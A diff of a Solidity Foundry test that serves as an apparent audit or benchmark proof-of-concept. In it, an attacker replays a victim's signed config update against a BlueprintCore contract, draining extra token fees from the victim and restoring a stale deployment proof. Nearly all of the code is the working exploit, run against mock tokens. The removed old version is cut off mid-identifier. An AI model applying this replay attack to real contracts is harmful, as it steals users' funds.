@@ -2,76 +2,93 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../src/BlueprintCore.sol";
 
 contract Exploit_112_L07_r1 is ExhibitHarness {
-    address internal alice;
-    address internal bob;
-    bytes32 internal reqID;
+    uint256 private constant ALICE_PK = 0xA11CE;
+    address private constant BOB = address(0xB0B);
+
+    uint256 private constant CREATE_COST = 100e18;
+    uint256 private constant UPDATE_COST = 100e18;
+
+    string private constant SERVER_URL = "app.crestal.network";
+    string private constant BASE64_PROPOSAL = "base64Proposal";
+    string private constant UPDATE_CONFIG_1 = "update-config-v1";
+    string private constant UPDATE_CONFIG_2 = "update-config-v2";
+    string private constant PROOF_NEW = "new-proof";
+    string private constant PROOF_OLD = "old-proof-stale";
+
+    address private alice;
 
     function exploit() internal override {
-        alice = vm.addr(0xA11CE);
-        bob = address(0xB0B);
-
-        _setupPayments();
-
-        _victim(alice);
-        _attacker(bob);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+        alice = vm.addr(ALICE_PK);
 
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
 
-        reqID = _createAgent();
-        _workerProof("proof1");
-        _doUpdatesAndReplay();
-    }
-
-    function _setupPayments() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100);
-
-        mockToken.mint(alice, 1000);
+        _configure();
+        mockToken.mint(alice, 1000e18);
         vm.prank(alice);
-        mockToken.approve(address(blueprint), 1000);
-    }
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-    function _createAgent() private returns (bytes32) {
-        vm.prank(alice);
-        return blueprint.createAgentWithToken(
-            projectId, "proposal", workerAddress, "server", address(mockToken)
-        );
-    }
+        _victim(alice);
+        _attacker(BOB);
+        _protocol(address(blueprint));
 
-    function _workerProof(string memory proof) private {
-        vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(projectId, reqID, proof);
-    }
+        uint256 initialAlice = mockToken.balanceOf(alice);
 
-    function _aliceUpdate(string memory cfg, bytes memory sig) private {
+        (bytes32 requestID, bytes32 usedProjectId) = _createAgent();
+
+        bytes memory sig1 = _signUpdate(usedProjectId, UPDATE_CONFIG_1);
+        bytes memory sig2 = _signUpdate(usedProjectId, UPDATE_CONFIG_2);
+
         vm.prank(alice);
         blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, reqID, cfg, sig
+            address(mockToken), usedProjectId, requestID, UPDATE_CONFIG_1, sig1
+        );
+
+        vm.prank(alice);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), usedProjectId, requestID, UPDATE_CONFIG_2, sig2
+        );
+
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(usedProjectId, requestID, PROOF_NEW);
+        assertEq(blueprint.getDeploymentProof(requestID), PROOF_NEW, "new proof not set");
+
+        uint256 beforeReplay = mockToken.balanceOf(alice);
+        vm.prank(BOB);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), usedProjectId, requestID, UPDATE_CONFIG_1, sig1
+        );
+        assertEq(beforeReplay - mockToken.balanceOf(alice), UPDATE_COST, "replay did not charge update cost");
+
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(usedProjectId, requestID, PROOF_OLD);
+        assertEq(blueprint.getDeploymentProof(requestID), PROOF_OLD, "stale proof not accepted");
+
+        assertEq(
+            initialAlice - mockToken.balanceOf(alice),
+            CREATE_COST + 3 * UPDATE_COST,
+            "unexpected victim loss"
         );
     }
 
-    function _doUpdatesAndReplay() private {
-        string memory cfg1 = "config1";
-        (bytes memory sig1, ) = generateSignature(projectId, cfg1, "app.crestal.network");
-        _aliceUpdate(cfg1, sig1);
+    function _configure() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), CREATE_COST);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), UPDATE_COST);
+    }
 
-        _workerProof("proof2");
+    function _createAgent() private returns (bytes32 requestID, bytes32 usedProjectId) {
+        usedProjectId = projectId;
+        (bytes memory sig, ) = generateSignature(usedProjectId, BASE64_PROPOSAL, SERVER_URL);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            usedProjectId, BASE64_PROPOSAL, workerAddress, SERVER_URL, address(mockToken), sig
+        );
+    }
 
-        string memory cfg2 = "config2";
-        (bytes memory sig2, ) = generateSignature(projectId, cfg2, "app.crestal.network");
-        _aliceUpdate(cfg2, sig2);
-
-        _workerProof("proof3");
-        _assertGeneratedProof();
-
-        uint256 beforeBal = mockToken.balanceOf(alice);
-
-        vm.prank(bob);
-        blueprint.updateWorkerDe
+    function _signUpdate(bytes32 usedProjectId, string memory config) private view returns (bytes memory) {
+        (bytes memory sig, ) = generateSignature(usedProjectId, config, SERVER_URL);
+        return sig;
+    }
+}
